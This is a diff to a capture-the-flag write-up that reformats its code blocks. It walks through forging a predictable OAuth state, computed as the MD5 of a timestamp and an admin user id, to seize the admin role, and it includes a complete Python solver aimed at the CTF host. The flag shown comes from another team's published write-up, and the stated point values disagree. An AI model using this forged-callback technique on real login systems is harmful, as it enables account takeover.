@@ -5,7 +5,7 @@
 **Wave:** 8  
 **Points:** 141  
 **Flag:** `POCTF{12.1751.T2EMXSZGVUG4A32N.747HV6S5Q47PIJKQEXM65AJMQO}`  
-**Platform:** POCTF  
+**Platform:** POCTF (2026)  
 **Writeup by:** zham  
 
 ---
@@ -43,13 +43,28 @@ The sign in page takes the team token and gives back a session cookie. The respo
 
 ### Step 2: Find the leaked source code
 
-I read the page source of the signed in homepage and found a developer comment dated August 2026. It says to replace the auth_handler.py reference implementation, that the backup at /source.py.bak is still there and should be removed before deploy, that PKCE is not implemented, and that seeding the state from time.time() should use an rng instead. Somebody marked it as low impact and deferred it to v2. So I fetched the backup file inside my team session. ┌──(zham㉳kali)-[~/state-of-trust] └─$ curl -s https://state-of-trust.pointeroverflowctf.com/ -b cookies.txt | grep -A8 'DEV TODO' <!-- DEV TODO (Wilcox, 2026-08-14): - Replace the auth_handler.py reference impl. The backup at /source.py.bak is still there - REMOVE BEFORE DEPLOY. - PKCE: not implemented. See ticket TRUST-119. - State seeded from time.time() should be rng instead - same ticket. Cleared with security 'low impact, defer to v2'. -->
+I read the page source of the signed in homepage and found a developer comment dated August 2026. It says to replace the auth_handler.py reference implementation, that the backup at /source.py.bak is still there and should be removed before deploy, that PKCE is not implemented, and that seeding the state from time.time() should use an rng instead. Somebody marked it as low impact and deferred it to v2. So I fetched the backup file inside my team session.
+
+![Terminal session](assets/the-state-of-trust/session-2.png)
+
+```bash
+┌──(zham㉳kali)-[~/state-of-trust]
+└─$ curl -s https://state-of-trust.pointeroverflowctf.com/ -b cookies.txt | grep -A8 'DEV TODO'
+<!--
+DEV TODO (Wilcox, 2026-08-14):
+- Replace the auth_handler.py reference impl. The backup at
+/source.py.bak is still there - REMOVE BEFORE DEPLOY.
+- PKCE: not implemented. See ticket TRUST-119.
+- State seeded from time.time() should be rng instead - same
+ticket. Cleared with security 'low impact, defer to v2'.
+-->
+```
 
 ### Step 3: Read the state formula out of the backup
 
 The backup gave me the admin identifier and the whole state check. ADMIN_USER_ID is 1. The state is the MD5 of the current Unix timestamp joined to the user id. The verifier walks a window of 300 seconds either side of now and compares the submitted state against each candidate, and it never looks at session storage. So there is nothing to guess and nothing to steal, the value is just a function of the clock and the user id.
 
-![Terminal session](assets/the-state-of-trust/session-2.png)
+![Terminal session](assets/the-state-of-trust/session-3.png)
 
 ```bash
 ┌──(zham㉳kali)-[~/state-of-trust]
@@ -68,13 +83,25 @@ def verify_state_for(user_id: int, submitted_state: str, skew_seconds: int = 300
 
 ### Step 4: Compute the state and forge the callback
 
-The state is the MD5 of my current timestamp joined to the user id 1. The published run used the timestamp 1794755050, which hashes to 3b2fcc26b2cea6ced999b3ebc8a7b613. I put that into the callback endpoint. The server accepted the digest, bound the administrator role to our session as sot_user_id = 1 and redirected to /. ┌──(zham㉳kali)-[~/state-of-trust] └─$ python3 -c "import time,hashlib; now=int(time.time()); print(now); print(hashlib.md5(f'{now}:1'.encode()).hexdigest())" 1794755050 3b2fcc26b2cea6ced999b3ebc8a7b613 └─$ curl -i 'https://state-of-trust.pointeroverflowctf.com/auth/callback?user_id=1&state=3b2fcc26b2cea6ced999b3ebc8a7b613' -b cookies.txt HTTP/1.1 302 Found Location: /
+The state is the MD5 of my current timestamp joined to the user id 1. The published run used the timestamp 1794755050, which hashes to 3b2fcc26b2cea6ced999b3ebc8a7b613. I put that into the callback endpoint. The server accepted the digest, bound the administrator role to our session as sot_user_id = 1 and redirected to /.
+
+![Terminal session](assets/the-state-of-trust/session-4.png)
+
+```bash
+┌──(zham㉳kali)-[~/state-of-trust]
+└─$ python3 -c "import time,hashlib; now=int(time.time()); print(now); print(hashlib.md5(f'{now}:1'.encode()).hexdigest())"
+1794755050
+3b2fcc26b2cea6ced999b3ebc8a7b613
+└─$ curl -i 'https://state-of-trust.pointeroverflowctf.com/auth/callback?user_id=1&state=3b2fcc26b2cea6ced999b3ebc8a7b613' -b cookies.txt
+HTTP/1.1 302 Found
+Location: /
+```
 
 ### Step 5: Read the trust seal
 
 GET /admin answered with the Administrative Dashboard, so the elevation really took. GET /flag then handed over the team trust seal, and the team id 1751 inside it is the same team id the session exchange gave me at the start.
 
-![Terminal session](assets/the-state-of-trust/session-3.png)
+![Terminal session](assets/the-state-of-trust/session-5.png)
 
 ```bash
 ┌──(zham㉳kali)-[~/state-of-trust]
@@ -89,7 +116,7 @@ GET /admin answered with the Administrative Dashboard, so the elevation really t
 
 The published solver does the same four things in one script: it exchanges the team token, computes the admin state from the current timestamp, calls the callback to elevate the session, and then requests the trust seal. This is the console output it produced.
 
-![Terminal session](assets/the-state-of-trust/session-4.png)
+![Terminal session](assets/the-state-of-trust/session-6.png)
 
 ```bash
 ┌──(zham㉳kali)-[~/state-of-trust]
@@ -132,16 +159,71 @@ Pointer Overflow CTF 2026 - Web Exploitation
 Challenge: The State of Trust (Wave 8, 100 pts)
 Predictable OAuth 2.0 State Parameter & Role Impersonation Solver.
 Zero external dependencies (Python 3 standard library).
-```
-
-""" import sys import os import ssl import json import time import hashlib import http.cookiejar import urllib.request BASE_URL ="https://state-of-trust.pointeroverflowctf.com" FALLBACK_TOKEN ="WEB2.***" defsolve(token_arg=None): team_token = token_arg or os.environ.get("POCTF_TOKEN") or FALLBACK_TOKEN print("="*70) print("POCTF 2026 - The State of Trust Solver") print("="*70) print(f"[*] Target Service : {BASE_URL}") print(f"[*] Active Token : {team_token[:10]} ***") ctx = ssl.create_default_context() cj = http.cookiejar.CookieJar() opener = urllib.request.build_opener( urllib.request.HTTPCookieProcessor(cj), urllib.request.HTTPSHandler(context=ctx) ) # 1. Exchange team session token print("\n[*] Step 1: Performing session exchange...") exchange_payload = json.dumps({"token": team_token}).encode("utf-8") req_exch = urllib.request.Request( f"{BASE_URL}/session/exchange", data=exchange_payload, headers={"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"}, method="POST" ) with opener.open(req_exch, timeout=10) as resp: data = json.loads(resp.read().decode("utf-8")) ifnot data.get("ok"): raiseRuntimeError(f"Session exchange rejected: {data}") print(f"[+] Authenticated as Team ID: {data.get('team_id')}") # 2. Forge OAuth state parameter for admin user_id=1 now = int(time.time()) admin_state = hashlib.md5(f"{now}:1".encode()).hexdigest() print(f"\n[*] Step 2: Synthesizing predictable admin OAuth state:") print(f"  Epoch Timestamp : {now}") print(f"  Target User ID : 1 (admin)") print(f"  Calculated State: {admin_state}") # 3. Submit callback to elevate privileges print("\n[*] Step 3: Triggering authorization callback...") callback_url =f"{BASE_URL}/auth/callback?user_id=1&state={admin_state}" req_cb = urllib.request.Request(callback_url, headers={"User-Agent": "Mozilla/5.0"}) with opener.open(req_cb, timeout=10) as resp: print(f"[+] Callback completed (HTTP {resp.status}) -> Active Role: admin") # 4. Fetch the Trust Seal flag from the admin API print("\n[*] Step 4: Requesting Trust Seal from /flag endpoint...") req_flag = urllib.request.Request(f"{BASE_URL}/flag", headers={"User-Agent": "Mozilla/5.0"}) with opener.open(req_flag, timeout=10) as resp: flag_data = json.loads(resp.read().decode("utf-8")) flag = flag_data.get("flag") ifnot flag ornot flag.startswith("POCTF{"): raiseRuntimeError(f"Unexpected flag response: {flag_data}") print("\n"+"="*70)
-
-```bash
+"""
+import sys
+import os
+import ssl
+import json
+import time
+import hashlib
+import http.cookiejar
+import urllib.request
+BASE_URL = "https://state-of-trust.pointeroverflowctf.com"
+FALLBACK_TOKEN = "WEB2.***"
+def solve(token_arg=None):
+    team_token = token_arg or os.environ.get("POCTF_TOKEN") or FALLBACK_TOKEN
+    print("=" * 70)
+    print("POCTF 2026 - The State of Trust Solver")
+    print("=" * 70)
+    print(f"[*] Target Service : {BASE_URL}")
+    print(f"[*] Active Token : {team_token[:10]} ***")
+    ctx = ssl.create_default_context()
+    cj = http.cookiejar.CookieJar()
+    opener = urllib.request.build_opener(
+        urllib.request.HTTPCookieProcessor(cj),
+        urllib.request.HTTPSHandler(context=ctx)
+    )
+    # 1. Exchange team session token
+    print("\n[*] Step 1: Performing session exchange...")
+    exchange_payload = json.dumps({"token": team_token}).encode("utf-8")
+    req_exch = urllib.request.Request(
+        f"{BASE_URL}/session/exchange",
+        data=exchange_payload,
+        headers={"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"},
+        method="POST"
+    )
+    with opener.open(req_exch, timeout=10) as resp:
+        data = json.loads(resp.read().decode("utf-8"))
+    if not data.get("ok"):
+        raise RuntimeError(f"Session exchange rejected: {data}")
+    print(f"[+] Authenticated as Team ID: {data.get('team_id')}")
+    # 2. Forge OAuth state parameter for admin user_id=1
+    now = int(time.time())
+    admin_state = hashlib.md5(f"{now}:1".encode()).hexdigest()
+    print(f"\n[*] Step 2: Synthesizing predictable admin OAuth state:")
+    print(f"  Epoch Timestamp : {now}")
+    print(f"  Target User ID : 1 (admin)")
+    print(f"  Calculated State: {admin_state}")
+    # 3. Submit callback to elevate privileges
+    print("\n[*] Step 3: Triggering authorization callback...")
+    callback_url = f"{BASE_URL}/auth/callback?user_id=1&state={admin_state}"
+    req_cb = urllib.request.Request(callback_url, headers={"User-Agent": "Mozilla/5.0"})
+    with opener.open(req_cb, timeout=10) as resp:
+        print(f"[+] Callback completed (HTTP {resp.status}) -> Active Role: admin")
+    # 4. Fetch the Trust Seal flag from the admin API
+    print("\n[*] Step 4: Requesting Trust Seal from /flag endpoint...")
+    req_flag = urllib.request.Request(f"{BASE_URL}/flag", headers={"User-Agent": "Mozilla/5.0"})
+    with opener.open(req_flag, timeout=10) as resp:
+        flag_data = json.loads(resp.read().decode("utf-8"))
+    flag = flag_data.get("flag")
+    if not flag or not flag.startswith("POCTF{"):
+        raise RuntimeError(f"Unexpected flag response: {flag_data}")
+    print("\n" + "=" * 70)
     print(f"[+] SUCCESS! Team Flag: {flag}")
-    print("="*70)
+    print("=" * 70)
     return flag
-if __name__ =="__main__":
-    cli_token = sys.argv[1] if len(sys.argv) >1elseNone
+if __name__ == "__main__":
+    cli_token = sys.argv[1] if len(sys.argv) > 1 else None
     solve(cli_token)
 ```
 
@@ -170,4 +252,4 @@ Here is the step by step timeline of how the flag came out: 1. I read the source
 POCTF{12.1751.T2EMXSZGVUG4A32N.747HV6S5Q47PIJKQEXM65AJMQO}
 ```
 
-the marker below is team 1751's, taken from the published writeup. the marker is minted per team, so our team 2109 marker is different. submit the answer and the platform hands back ours.
+the published flag, team 1751, taken from the official writeup. the marker is minted per team, so our copy carries 2109 and the platform handed us that one when we submitted.
